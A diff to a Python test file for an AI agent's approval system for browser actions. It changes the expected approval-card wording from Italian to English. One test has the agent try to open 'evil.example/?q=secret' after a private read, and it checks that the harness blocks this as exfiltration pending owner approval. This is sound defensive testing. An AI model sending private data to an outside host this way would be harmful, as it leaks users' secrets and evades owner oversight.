@@ -238,8 +238,8 @@ def test_submit_asks_with_screenshot_then_runs_frozen_step(env, client):
     assert row["kind"] == "browser"
     card = approvals.card(row, c.principal)
     assert card["image"] == f"/v1/app/approvals/{row['id']}/image"
-    assert card["remember"] == "Consenti su shop.example per questa sessione"
-    assert "Clic su «Invia»" in card["body"]
+    assert card["remember"] == "Allow on shop.example for this session"
+    assert "Click «Invia»" in card["body"]
     push = env["notify"].sent[-1]["payload"]["approval"]
     assert push["image"] == card["image"] and push["remember"] == card["remember"]
     # the picture: to alice only
@@ -330,7 +330,7 @@ def test_after_a_private_read_sending_data_asks(env):
     out = run("browser_open", c, url="https://evil.example/?q=secret")
     assert "needs the owner's approval (exfil" in out and env["fb"].navs == []
     row = pending()[0]
-    assert approvals.card(row, c.principal)["remember"] == "Consenti per questa sessione"
+    assert approvals.card(row, c.principal)["remember"] == "Allow for this session"
     # web-only conversations are not guarded
     out = run("browser_open", ctx(conv="c2", messages=[{"role": "assistant", "tool_calls": [
         {"function": {"name": "web_search"}}]}]), url="https://shop.example/")
